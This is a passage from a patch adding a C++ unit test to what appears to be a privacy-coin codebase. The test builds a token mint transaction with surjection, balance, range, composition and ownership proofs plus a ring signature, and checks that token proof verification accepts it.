++  rct::hash_to_p3(H_p3, ring_P[real_index]);
++  rct::key H;
++  ge_p3_tobytes(H.bytes, &H_p3);
++  rct::key I;
++  rct::scalarmultKey(I, H, spend_secret);
++
++  transaction tx{};
++  tx.version = txversion::v4_tx_types;
++  tx.type = txtype::mint_token;
++
++  txin_zy_input zin{};
++  zin.key_offsets = {0, 1, 2, 3};
++  zin.k_image = rct::rct2ki(I);
++  tx.vin.push_back(zin);
++
++  const rct::key T_out = rct::blindTokenId(token_id_pt, blind_r);
++  const rct::key C_out = rct::commitToken(out_mask, T_out, amount);
++  tx_out_zyphora zout{};
++  zout.stealth_address = rct::rct2pk(rct::pkGen());
++  zout.amount_commitment = rct::rct2pk(C_out);
++  memcpy(&zout.blinded_token_id, T_out.bytes, sizeof(zout.blinded_token_id));
++  tx.vout.push_back(tx_out{0, zout});
++  tx.output_unlock_times.resize(tx.vout.size());
++
++  tx_extra_token_descriptor_operation tdo{};
++  tdo.operation_type = operation::mint_token;
++  tdo.fields = token_field_token_id | token_field_amount | token_field_amount_commitment;
++  tdo.token_id = id;
++  tdo.amount = amount;
++  tdo.amount_commitment = zout.amount_commitment;
++  ASSERT_TRUE(add_token_descriptor_operation_to_tx_extra(tx.extra, tdo));
++
++  tx.rct_signatures.type = rct::RCTType::BulletproofPlus;
++  tx.rct_signatures.message = zero_scalar;
++  tx.rct_signatures.txnFee = 0;
++  tx.rct_signatures.mixRing.resize(1);
++  tx.rct_signatures.mixRing[0].resize(1);
++  tx.rct_signatures.mixRing[0][0].dest = rct::pkGen();
++  tx.rct_signatures.mixRing[0][0].mask = rct::pkGen();
++  tx.rct_signatures.ecdhInfo.resize(1);
++  tx.rct_signatures.outPk.resize(1);
++  tx.rct_signatures.outPk[0].dest = zero_scalar;
++  tx.rct_signatures.outPk[0].mask = rct::pkGen();
++
++  const rct::key token_proof_message =
++      rct::get_hf22_token_proof_message(tx, pubkeys, hw::get_device("default"));
++
++  // Surjection proof (BGE): ring = [pseudo_T, H_tdo]
++  rct::keyV surjection_ring;
++  surjection_ring.push_back(pseudo_T);
++  surjection_ring.push_back(token_id_pt);
++  rct::key sum_r;
++  sc_add(sum_r.bytes, real_r.bytes, pseudo_token_r.bytes);
++  rct::key bge_r;
++  sc_sub(bge_r.bytes, blind_r.bytes, sum_r.bytes);
++  crypto::BGE_proof_s bge{};
++  ASSERT_TRUE(crypto::generate_BGE_proof(token_proof_message, surjection_ring, T_out, bge_r, 0, bge));
++  rct::zy_token_surjection_proof sp{};
++  sp.bge_proofs.push_back(std::move(bge));
++  tx.token_proofs.push_back(std::move(sp));
++
++  // Balance proof
++  rct::key P;
++  rct::subKeys(P, pseudo_A, C_out);
++  rct::key mask_delta;
++  sc_sub(mask_delta.bytes, pseudo_amount_mask.bytes, out_mask.bytes);
++  rct::key secret_x, real_r_amt, blind_r_amt;
++  sc_mul(real_r_amt.bytes, real_r.bytes, rct::d2h(amount).bytes);
++  sc_mul(blind_r_amt.bytes, blind_r.bytes, rct::d2h(amount).bytes);
++  sc_sub(secret_x.bytes, real_r_amt.bytes, blind_r_amt.bytes);
++  rct::zy_balance_proof bal{};
++  bal.P = P;
++  ASSERT_TRUE(crypto::generate_linear_composition_proof(
++      token_proof_message, P, mask_delta, secret_x, bal.lcp));
++  tx.token_proofs.push_back(std::move(bal));
++
++  // Range proof
++  rct::keyV amounts{rct::d2h(amount)};
++  rct::keyV real_masks{out_mask};
++  rct::keyV aux_masks{rct::skGen()};
++  rct::keyV real_commitments{C_out};
++  rct::keyV tags{T_out};
++  rct::BulletproofPlus bpp = rct::bulletproof_plus_PROVE(amounts, aux_masks);
++  ASSERT_EQ(bpp.V.size(), 1u);
++  rct::keyV aux_commitments(1);
++  aux_commitments[0] = rct::scalarmult8(bpp.V[0]);
++  rct::zy_outs_range_proof rp{};
++  ASSERT_TRUE(crypto::generate_vector_ug_aggregation_proof(
++      token_proof_message, amounts, real_masks, aux_masks,
++      real_commitments, aux_commitments, tags, rp.aggregation_proof));
++  rp.bpp = std::move(bpp);
++  tx.token_proofs.push_back(std::move(rp));
++
++  // AOP composition proof (valid over tx prefix hash)
++  crypto::hash prefix_hash;
++  get_transaction_prefix_hash(tx, prefix_hash);
++  rct::key A;
++  rct::subKeys(A, C_out, rct::scalarmultKey(token_id_pt, rct::d2h(amount)));
++  rct::key aop_secret_x;
++  sc_mul(aop_secret_x.bytes, blind_r.bytes, rct::d2h(amount).bytes);
++  rct::token_operation_proof aop{};
++  aop.flags = 1;
++  ASSERT_TRUE(crypto::generate_linear_composition_proof(
++      rct::hash2rct(prefix_hash), A, out_mask, aop_secret_x, aop.composition_proof));
++  tx.token_proofs.push_back(std::move(aop));
++
++  // Ownership proof
++  rct::token_operation_ownership_proof ownership{};
++  const rct::key ownership_msg =
++      rct::get_hf22_token_ownership_message(rct::hash2rct(prefix_hash), tx.token_proofs);
++  ASSERT_TRUE(crypto::generate_schnorr_sig(
++      ownership_msg, rct::scalarmultBase(owner_secret), owner_secret, ownership.sig));
++  tx.token_proofs.push_back(std::move(ownership));
++
++  // ZY_sig
++  const rct::key zy_sig_msg = rct::get_hf22_token_sig_message(token_proof_message, tx.token_proofs);
++  rct::ZY_sig zy_sig = rct::genZYSig(
++      zy_sig_msg, ring_P, ring_A, ring_T, spend_secret, f, t, pseudo_A, pseudo_T, real_index);
++  ASSERT_EQ(memcmp(&zin.k_image, zy_sig.clsag_sig.I.bytes, 32), 0);
++  tx.zy_sig.push_back(zy_sig);
++
++  std::string reason;
++  EXPECT_TRUE(rct::verTokenProofs(tx, pubkeys, token_id_rings, reason)) << reason;
++}
++
+ TEST_F(TokenSecurity, BurnCannotUseNativeInputsToReduceTokenSupply)
+ {
+   std::string reason;
